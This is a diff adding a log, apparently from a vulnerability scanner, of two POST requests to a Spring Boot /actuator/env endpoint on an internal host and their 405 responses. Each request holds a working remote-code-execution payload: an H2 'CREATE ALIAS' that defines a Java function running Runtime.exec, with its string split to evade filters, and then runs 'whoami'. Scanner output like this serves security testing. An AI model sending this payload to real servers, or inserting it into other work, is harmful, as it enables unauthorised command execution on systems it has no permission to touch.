@@ -1,0 +1,46 @@
+[springboot-h2-db-rce] Dumped HTTP request for http://gateway:8080/actuator/env
+
+
+POST /actuator/env HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Safari/605.4.24
+Connection: close
+Content-Length: 363
+Content-Type: application/json
+Accept-Encoding: gzip
+
+{
+  "name":"spring.datasource.hikari.connection-test-query",
+  "value":"CREATE ALIAS EXEC AS CONCAT('String shellexec(String cmd) throws java.io.IOException { java.util.Scanner s = new',' java.util.Scanner(Runtime.getRun','time().exec(cmd).getInputStream()); if (s.hasNext()) {return s.next();} throw new IllegalArgumentException(); }');CALL EXEC('whoami');"
+}
+[springboot-h2-db-rce] Dumped HTTP response http://gateway:8080/actuator/env
+
+HTTP/1.1 405 Method Not Allowed
+Connection: close
+Content-Length: 137
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.685+00:00","path":"/actuator/env","status":405,"error":"Method Not Allowed","requestId":"4a16aa8b-367"}
+[springboot-h2-db-rce] Dumped HTTP request for http://gateway:8080/actuator/env
+
+
+POST /actuator/env HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:125.0) Gecko/20100101 Firefox/125.0
+Connection: close
+Content-Length: 363
+Content-Type: application/json
+Accept-Encoding: gzip
+
+{
+  "name":"spring.datasource.hikari.connection-test-query",
+  "value":"CREATE ALIAS EXEC AS CONCAT('String shellexec(String cmd) throws java.io.IOException { java.util.Scanner s = new',' java.util.Scanner(Runtime.getRun','time().exec(cmd).getInputStream()); if (s.hasNext()) {return s.next();} throw new IllegalArgumentException(); }');CALL EXEC('whoami');"
+}
+[springboot-h2-db-rce] Dumped HTTP response http://gateway:8080/actuator/env
+
+HTTP/1.1 405 Method Not Allowed
+Connection: close
+Content-Length: 137
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:07.860+00:00","path":"/actuator/env","status":405,"error":"Method Not Allowed","requestId":"30e8081f-394"}
